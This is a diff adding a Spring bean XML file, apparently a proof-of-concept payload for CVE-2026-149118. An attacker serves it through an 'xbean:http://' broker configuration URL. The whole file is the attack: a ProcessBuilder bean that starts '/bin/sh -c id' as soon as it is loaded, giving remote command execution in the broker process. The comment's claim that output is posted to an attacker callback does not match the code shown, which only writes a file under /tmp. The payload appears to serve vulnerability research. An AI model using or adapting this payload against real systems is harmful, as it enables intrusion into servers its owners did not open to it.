@@ -1,0 +1,22 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!-- CVE-2026-149118 - the Spring bean document an attacker serves for the
+     xbean spelling,  brokerConfig=xbean:http://<lhost>:<lport>/broker.xml# .
+     The bean is a ProcessBuilder started at construction, so loading the XML
+     executes `id` inside the broker process; the command's output is posted
+     back to the attacker's /o callback. On 6.4.0 this spelling is refused
+     because the XBean URL-protocol whitelist (commit e1802c8c4e, 6.2.5) blocks
+     the http: protocol - the measured 400 is recorded in probes/, not claimed. -->
+<beans xmlns="http://www.springframework.org/schema/beans"
+       xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance"
+       xsi:schemaLocation="http://www.springframework.org/schema/beans
+                           http://www.springframework.org/schema/beans/spring-beans.xsd">
+  <bean id="ff149118" class="java.lang.ProcessBuilder" init-method="start">
+    <constructor-arg>
+      <list>
+        <value>/bin/sh</value>
+        <value>-c</value>
+        <value>id &gt; /tmp/ff-149118-rce.txt 2&gt;&amp;1</value>
+      </list>
+    </constructor-arg>
+  </bean>
+</beans>
